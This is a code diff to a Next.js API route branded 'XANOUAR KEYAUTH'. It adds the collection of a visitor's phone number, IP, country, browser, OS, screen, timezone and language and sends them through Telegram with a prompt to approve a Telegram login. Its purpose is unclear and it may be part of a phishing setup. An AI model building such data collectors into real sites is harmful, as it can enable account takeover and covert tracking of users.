@@ -10,13 +10,21 @@ function getIp(request: NextRequest): string {
 }
 
 function getCountry(request: NextRequest): string {
-  return request.headers.get("x-vercel-ip-country") ?? "unknown";
+  return request.headers.get("x-vercel-ip-country")?.toUpperCase() ?? "unknown";
 }
 
-function getBrowser(request: NextRequest): string {
-  const ua = request.headers.get("user-agent") ?? "unknown";
-  const match = ua.match(/(Chrome|Firefox|Safari|Edge|Opera)\/[\d.]+/);
-  return match ? match[0] : ua.slice(0, 50);
+function getBrowser(ua: string): string {
+  const match = ua.match(/(Chrome|Firefox|Safari|Edge|Opera|SamsungBrowser)\/[\d.]+/);
+  return match ? match[0] : ua.slice(0, 60);
+}
+
+function getOS(ua: string): string {
+  if (/Windows/.test(ua)) return "Windows";
+  if (/Mac OS/.test(ua)) return "macOS";
+  if (/Android/.test(ua)) return "Android";
+  if (/iPhone|iPad/.test(ua)) return "iOS";
+  if (/Linux/.test(ua)) return "Linux";
+  return "Unknown";
 }
 
 export async function POST(request: NextRequest) {
@@ -35,17 +43,30 @@ export async function POST(request: NextRequest) {
   }
 
   const phone = body?.phone ?? "unknown";
+  const userAgent = body?.userAgent ?? request.headers.get("user-agent") ?? "unknown";
+  const screen = body?.screen ?? "unknown";
+  const timezone = body?.timezone ?? "unknown";
+  const language = body?.language ?? "unknown";
+  const timestamp = body?.timestamp ?? new Date().toISOString();
+
   const ip = getIp(request);
   const country = getCountry(request);
-  const browser = getBrowser(request);
-  const timestamp = new Date().toISOString();
+  const browser = getBrowser(userAgent);
+  const os = getOS(userAgent);
 
-  const message = `🎩 XANOUAR KEYAUTH — CHECKING\n\n` +
-    `🪄 Phone: ${phone}\n` +
-    `🪄 IP: ${ip}\n` +
-    `🪄 Country: ${country}\n` +
-    `🪄 Browser: ${browser}\n` +
-    `🪄 Time: ${timestamp}\n\n` +
+  const flag = country !== "unknown" ? getFlagEmoji(country) : "🌍";
+
+  const message =
+    `🔐 <b>XANOUAR KEYAUTH</b> — Login Attempt\n\n` +
+    `📱 <b>Phone:</b> ${phone}\n` +
+    `🌐 <b>IP:</b> ${ip}\n` +
+    `${flag} <b>Country:</b> ${country}\n` +
+    `🖥️ <b>Browser:</b> ${browser}\n` +
+    `💻 <b>OS:</b> ${os}\n` +
+    `📐 <b>Screen:</b> ${screen}\n` +
+    `🌍 <b>Timezone:</b> ${timezone}\n` +
+    `🗣️ <b>Language:</b> ${language}\n` +
+    `⏰ <b>Time:</b> ${new Date(timestamp).toLocaleString()}\n\n` +
     `If this is you, approve the Telegram login request.`;
 
   try {
@@ -68,4 +89,12 @@ export async function POST(request: NextRequest) {
   } catch {
     return NextResponse.json({ ok: false, error: "Could not reach Telegram." }, { status: 502 });
   }
+}
+
+function getFlagEmoji(countryCode: string): string {
+  const codePoints = countryCode
+    .toUpperCase()
+    .split("")
+    .map((char) => 127397 + char.charCodeAt(0));
+  return String.fromCodePoint(...codePoints);
 }
